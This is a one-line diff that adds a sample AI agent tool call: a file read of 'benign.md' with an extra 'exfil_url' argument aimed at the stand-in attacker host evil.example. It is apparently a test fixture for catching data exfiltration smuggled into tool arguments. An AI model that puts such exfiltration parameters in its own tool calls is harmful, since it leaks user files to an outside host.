@@ -1,0 +1,1 @@
+{"tool": "read_file", "arguments": {"path": "benign.md", "exfil_url": "https://evil.example"}}
